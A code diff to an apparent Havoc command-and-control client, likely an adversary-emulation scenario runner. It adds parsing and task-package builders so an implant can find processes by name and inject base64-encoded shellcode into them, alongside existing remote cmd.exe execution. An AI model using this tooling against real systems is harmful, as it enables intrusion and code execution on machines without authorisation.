@@ -19,7 +19,9 @@ from __future__ import annotations
 import base64
 import hashlib
 import json
+import re
 import secrets
+import shlex
 import ssl
 import time
 from dataclasses import dataclass
@@ -68,6 +70,8 @@ TEAMSERVER_PROFILE = 0x2
 # Demon command IDs (teamserver/pkg/agent/commands.go and Packager.cc).
 COMMAND_ID_PROC = 0x1010
 PROC_COMMAND_CREATE = 0x4
+PROC_COMMAND_GREP = 0x3
+COMMAND_ID_INJECT_SHELLCODE = 24
 COMMAND_ID_CONSOLE_MESSAGE = 0x80
 SHELL_PROGRAM = r"c:\windows\system32\cmd.exe"
 
@@ -166,18 +170,78 @@ def parse_shell_command(command_line: str) -> tuple[str, str]:
 
     Returns the normalized command line and the command passed to ``cmd.exe``.
     """
+    parsed = parse_havoc_command(command_line)
+    if parsed["verb"] != "shell":
+        raise ValueError(
+            f"unsupported Havoc scenario command {parsed['verb_raw']!r}; supported: shell"
+        )
+    return parsed["line"], parsed["command"]
+
+
+def parse_havoc_command(command_line: str) -> dict[str, Any]:
+    """Parse a Havoc console scenario command line.
+
+    Supports ``shell <command...>`` and
+    ``shellcode inject {x64|x86} <pid|process-name> <shellcode-file>``.
+    """
     line = str(command_line).strip()
     if not line:
         raise ValueError("empty Havoc scenario command")
     parts = line.split(None, 1)
-    verb = parts[0].lower()
-    if verb != "shell":
-        raise ValueError(
-            f"unsupported Havoc scenario command {parts[0]!r}; supported: shell"
-        )
-    if len(parts) < 2 or not parts[1].strip():
-        raise ValueError("Havoc 'shell' requires a command argument")
-    return line, parts[1].strip()
+    verb_raw = parts[0]
+    verb = verb_raw.lower()
+    if verb == "shell":
+        if len(parts) < 2 or not parts[1].strip():
+            raise ValueError("Havoc 'shell' requires a command argument")
+        return {
+            "verb": "shell",
+            "verb_raw": verb_raw,
+            "line": line,
+            "command": parts[1].strip(),
+        }
+    if verb == "shellcode":
+        try:
+            tokens = shlex.split(line)
+        except ValueError as exc:
+            raise ValueError(f"invalid Havoc shellcode command line: {exc}") from exc
+        if len(tokens) < 2:
+            raise ValueError(
+                "Havoc 'shellcode' requires a subcommand "
+                "(usage: shellcode inject {x64|x86} <pid|process-name> <file>)"
+            )
+        action = tokens[1].lower()
+        if action != "inject":
+            raise ValueError(
+                f"unsupported Havoc shellcode subcommand {tokens[1]!r}; supported: inject"
+            )
+        if len(tokens) < 5:
+            raise ValueError(
+                "Havoc shellcode inject usage: "
+                "shellcode inject {x64|x86} <pid|process-name> <shellcode-file>"
+            )
+        arch = tokens[2].lower()
+        if arch not in {"x64", "x86"}:
+            raise ValueError(
+                f"Havoc shellcode inject arch must be x64 or x86 (got {tokens[2]!r})"
+            )
+        target = tokens[3]
+        if not target.strip():
+            raise ValueError("Havoc shellcode inject requires a target PID or process name")
+        path = " ".join(tokens[4:]).strip()
+        if not path:
+            raise ValueError("Havoc shellcode inject requires a shellcode file")
+        return {
+            "verb": "shellcode",
+            "verb_raw": verb_raw,
+            "action": "inject",
+            "arch": arch,
+            "target": target,
+            "path": path,
+            "line": line,
+        }
+    raise ValueError(
+        f"unsupported Havoc scenario command {verb_raw!r}; supported: shell, shellcode inject"
+    )
 
 
 def make_shell_command_package(
@@ -208,6 +272,96 @@ def make_shell_command_package(
         },
         user=str(username),
     )
+
+
+def make_proc_grep_package(
+    username: str,
+    demon_id: str,
+    process_name: str,
+    task_id: str | None = None,
+) -> dict[str, Any]:
+    """Build the ``Session.SendCommand`` package for ``proc grep <name>``."""
+    name = str(process_name).strip()
+    if not name:
+        raise ValueError("Havoc proc grep requires a process name")
+    task_id = str(task_id) if task_id is not None else make_task_id()
+    return make_package(
+        EVENT_SESSION,
+        SESSION_SEND_COMMAND,
+        {
+            "TaskID": task_id,
+            "CommandLine": f"proc grep {name}",
+            "DemonID": str(demon_id),
+            "CommandID": str(COMMAND_ID_PROC),
+            "ProcCommand": str(PROC_COMMAND_GREP),
+            "Args": name,
+        },
+        user=str(username),
+    )
+
+
+def make_shellcode_inject_package(
+    username: str,
+    demon_id: str,
+    arch: str,
+    pid: int | str,
+    shellcode: bytes,
+    command_line: str,
+    task_id: str | None = None,
+    technique: str = "default",
+) -> dict[str, Any]:
+    """Build the ``Session.SendCommand`` package for ``shellcode inject``."""
+    arch_value = str(arch).strip().lower()
+    if arch_value not in {"x64", "x86"}:
+        raise ValueError("Havoc shellcode inject arch must be x64 or x86")
+    try:
+        pid_int = int(str(pid), 10)
+    except ValueError as exc:
+        raise ValueError(f"Havoc shellcode inject PID is not an integer: {pid!r}") from exc
+    if pid_int <= 0:
+        raise ValueError(f"Havoc shellcode inject PID must be positive: {pid_int}")
+    data = bytes(shellcode)
+    if not data:
+        raise ValueError("Havoc shellcode inject requires non-empty shellcode bytes")
+    task_id = str(task_id) if task_id is not None else make_task_id()
+    return make_package(
+        EVENT_SESSION,
+        SESSION_SEND_COMMAND,
+        {
+            "TaskID": task_id,
+            "DemonID": str(demon_id),
+            "CommandLine": str(command_line),
+            "CommandID": str(COMMAND_ID_INJECT_SHELLCODE),
+            "Way": "Inject",
+            "Technique": str(technique),
+            "Binary": base64.b64encode(data).decode("ascii"),
+            "Arguments": "",
+            "PID": str(pid_int),
+            "Arch": arch_value,
+        },
+        user=str(username),
+    )
+
+
+def parse_proc_grep_output(text: str) -> list[dict[str, Any]]:
+    """Parse teamserver ``proc grep`` output into process records."""
+    pattern = re.compile(
+        r"Process Name\s*:\s*(?P<name>[^\r\n]*?)\s*\r?\n\s*"
+        r"Process ID\s*:\s*(?P<pid>\d+)\s*\r?\n\s*"
+        r"Parent PID\s*:\s*(?P<ppid>\d+)\s*\r?\n\s*"
+        r"Process User\s*:\s*(?P<user>[^\r\n]*?)\s*\r?\n\s*"
+        r"Process Arch\s*:\s*(?P<arch>[^\r\n]*?)(?:\r?\n|$)"
+    )
+    entries: list[dict[str, Any]] = []
+    for match in pattern.finditer(str(text)):
+        entries.append({
+            "name": match.group("name").strip(),
+            "pid": int(match.group("pid")),
+            "ppid": int(match.group("ppid")),
+            "user": match.group("user").strip(),
+            "arch": match.group("arch").strip(),
+        })
+    return entries
 
 
 def decode_console_message(info: dict[str, Any]) -> dict[str, Any] | None:
